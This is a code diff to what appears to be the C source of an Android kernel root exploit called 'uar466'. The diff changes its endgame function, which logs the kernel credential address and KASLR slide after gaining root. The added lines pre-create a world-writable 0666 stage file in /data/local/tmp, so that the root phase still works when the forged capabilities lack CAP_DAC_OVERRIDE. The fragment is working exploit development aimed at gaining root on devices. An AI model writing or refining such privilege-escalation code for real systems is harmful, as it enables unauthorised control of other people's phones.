@@ -13,10 +13,12 @@
  */
 #define _GNU_SOURCE
 #include <errno.h>
+#include <fcntl.h>
 #include <stdio.h>
 #include <stdlib.h>
 #include <string.h>
 #include <unistd.h>
+#include <sys/stat.h>
 #include <sys/types.h>
 
 #include "uar466.h"
@@ -29,6 +31,24 @@ void uar466_endgame(unsigned long cred, unsigned long slide)
     fprintf(stderr, "[E] root: cred=%lx slide=%lx uid=%d euid=%d\n", cred,
             slide, (int)getuid(), (int)geteuid());
     fflush(stderr);
+
+    /*
+     * The capability write can leave low bits clear when the TCP per-cpu
+     * reserve has a residual (e.g. CAP_DAC_OVERRIDE missing).  Root then
+     * cannot create a file in /data/local/tmp (0771 shell) or overwrite a
+     * shell-owned 0755 stage script.  Replace the path as the launching
+     * uid with a 0666 file first, so the root phase only has to open it.
+     */
+    {
+        int fd;
+
+        (void)unlink(kStage);
+        fd = open(kStage, O_WRONLY | O_CREAT | O_TRUNC, 0666);
+        if (fd >= 0) {
+            (void)fchmod(fd, 0666);
+            close(fd);
+        }
+    }
 
     /*
      * The engine raises CapPermitted/CapEffective/CapInheritable and CAP_BSET,
